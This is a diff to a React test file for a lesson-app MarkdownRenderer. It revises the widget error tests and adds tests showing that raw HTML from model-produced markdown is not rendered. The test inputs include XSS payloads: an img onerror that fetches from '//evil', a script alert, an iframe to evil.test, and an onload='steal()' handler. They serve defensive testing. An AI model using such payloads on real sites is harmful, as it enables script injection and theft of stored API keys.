@@ -182,15 +182,17 @@ describe('MarkdownRenderer', () => {
       expect(screen.getByTestId('mock-sandbox')).toBeInTheDocument();
     });
 
-    it('shows red error when <widget> tag id is not found in widgets array', () => {
+    it('reports a dangling widget reference instead of printing the marker', () => {
       const markdown = '<widget id="nonexistent-id"></widget>';
       render(<MarkdownRenderer markdown={markdown} widgets={[]} />);
 
-      expect(screen.getByText(/Widget Error: Configuration for ID/)).toBeInTheDocument();
+      expect(screen.getByRole('note')).toHaveTextContent(/missing from this lesson/);
       expect(screen.getByText('nonexistent-id')).toBeInTheDocument();
+      // The literal marker must never leak into the page.
+      expect(screen.queryByText(/\{\{widget:/)).not.toBeInTheDocument();
     });
 
-    it('shows yellow error when widget type is not registered in the registry', () => {
+    it('shows an unknown-widget message when the type is not registered', () => {
       const markdown = '<widget id="unregistered-type-widget"></widget>';
       const widgets = [
         {
@@ -202,12 +204,11 @@ describe('MarkdownRenderer', () => {
 
       render(<MarkdownRenderer markdown={markdown} widgets={widgets} />);
 
-      expect(screen.getByText(/Widget Error: Component type/)).toBeInTheDocument();
+      expect(screen.getByText(/Unknown widget type:/)).toBeInTheDocument();
       expect(screen.getByText('some-unregistered-type')).toBeInTheDocument();
     });
 
-    it('wraps widget in not-prose div to prevent typography interference', () => {
-      const markdown = '<widget id="prose-test-sandbox"></widget>';
+    it('renders <widget> and {{widget}} forms through the same wrapper', () => {
       const widgets: WidgetConfig[] = [
         {
           id: 'prose-test-sandbox',
@@ -220,12 +221,88 @@ describe('MarkdownRenderer', () => {
         },
       ];
 
-      const { container } = render(<MarkdownRenderer markdown={markdown} widgets={widgets} />);
+      const htmlForm = render(
+        <MarkdownRenderer markdown={'<widget id="prose-test-sandbox"></widget>'} widgets={widgets} />
+      );
+      const markerForm = render(
+        <MarkdownRenderer markdown={'{{widget:prose-test-sandbox}}'} widgets={widgets} />
+      );
 
-      // The widget wrapper should have not-prose class
-      const widgetWrapper = container.querySelector('.not-prose');
-      expect(widgetWrapper).toBeInTheDocument();
-      expect(widgetWrapper).toHaveClass('my-6', 'p-4', 'rounded-xl');
+      // Both dialects now resolve through the segment splitter, so neither can
+      // depend on raw-HTML rendering. Scoped to each container because both
+      // renders share the document.
+      expect(htmlForm.container.querySelector('[data-testid="mock-sandbox"]')).toBeTruthy();
+      expect(markerForm.container.querySelector('[data-testid="mock-sandbox"]')).toBeTruthy();
+      expect(htmlForm.container.querySelector('.my-5')).toBeTruthy();
+      expect(markerForm.container.querySelector('.my-5')).toBeTruthy();
+    });
+  });
+
+  /**
+   * Lesson markdown is model-produced from untrusted input (a pasted article or a
+   * fetched URL), so raw HTML in it is an injection channel into this origin, where
+   * API keys live in localStorage. These assert the channel is closed.
+   */
+  describe('raw HTML is not rendered (injection defence)', () => {
+    it('does not render an <img> with an event handler', () => {
+      const { container } = render(
+        <MarkdownRenderer
+          markdown={'Before\n\n<img src="x" onerror="fetch(`//evil`)" />\n\nAfter'}
+          widgets={[]}
+        />
+      );
+
+      expect(container.querySelector('img')).toBeNull();
+    });
+
+    it('does not render a script tag or an inline iframe', () => {
+      const { container } = render(
+        <MarkdownRenderer
+          markdown={'Text\n\n<script>alert(1)</script>\n\n<iframe src="https://evil.test"></iframe>'}
+          widgets={[]}
+        />
+      );
+
+      expect(container.querySelector('script')).toBeNull();
+      expect(container.querySelector('iframe')).toBeNull();
+    });
+
+    it('does not turn a widget marker into an HTML element', () => {
+      const { container } = render(
+        <MarkdownRenderer markdown={'<widget id="x" onload="steal()"></widget>'} widgets={[]} />
+      );
+
+      expect(container.querySelector('widget')).toBeNull();
+      // Surfaced as the missing-widget note rather than silently swallowed.
+      expect(screen.getByRole('note')).toBeInTheDocument();
+    });
+
+    it('still renders safe markdown: links, lists, tables and code', () => {
+      const markdown = [
+        '# Title',
+        '',
+        'A [link](https://example.com) and **bold** text.',
+        '',
+        '- item one',
+        '- item two',
+        '',
+        '| a | b |',
+        '| - | - |',
+        '| 1 | 2 |',
+        '',
+        '```js',
+        'const x = 1;',
+        '```',
+      ].join('\n');
+
+      const { container } = render(<MarkdownRenderer markdown={markdown} widgets={[]} />);
+
+      const anchor = container.querySelector('a[href="https://example.com"]');
+      expect(anchor).toBeTruthy();
+      expect(anchor?.getAttribute('rel')).toBe('noopener noreferrer');
+      expect(container.querySelectorAll('li')).toHaveLength(2);
+      expect(container.querySelector('table')).toBeTruthy();
+      expect(container.textContent).toContain('const x = 1;');
     });
   });
 
